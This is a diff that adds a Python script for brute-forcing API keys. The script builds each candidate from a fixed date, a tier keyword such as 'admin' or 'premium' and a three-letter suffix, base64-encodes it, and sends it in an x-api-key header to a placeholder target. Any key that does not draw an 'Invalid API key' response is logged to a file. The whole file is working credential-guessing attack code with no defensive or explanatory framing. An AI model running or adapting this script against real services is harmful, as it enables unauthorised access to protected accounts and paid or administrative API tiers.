@@ -1,0 +1,38 @@
+import itertools
+import base64
+import requests
+
+# Config
+url = "http://target"
+timestamp = "20250830"
+keywords = ["enterprise", "premium", "pro", "admin", "vip"]
+charset = "abcdefghijklmnopqrstuvwxyz"
+suffix_length = 3
+
+# Track successes
+valid_keys = []
+
+# Loop through keywords and brute-force suffix
+for keyword in keywords:
+    for suffix in itertools.product(charset, repeat=suffix_length):
+        suffix_str = ''.join(suffix)
+        raw_key = f"{timestamp}{keyword}{suffix_str}"
+        b64_key = base64.b64encode(raw_key.encode()).decode()
+
+        headers = {
+            "x-api-key": b64_key
+        }
+
+        response = requests.get(url, headers=headers)
+        
+        # Analyze response — adjust logic if needed
+        if "Invalid API key" not in response.text and "Invalid API key type" not in response.text:
+            print(f"[+] Potential valid key found: {b64_key} ({raw_key})")
+            valid_keys.append((b64_key, raw_key))
+
+# Save results
+with open("found_keys.txt", "w") as f:
+    for b64_key, raw_key in valid_keys:
+        f.write(f"{raw_key} -> {b64_key}\n")
+
+print(f"Done. Found {len(valid_keys)} candidate keys.")
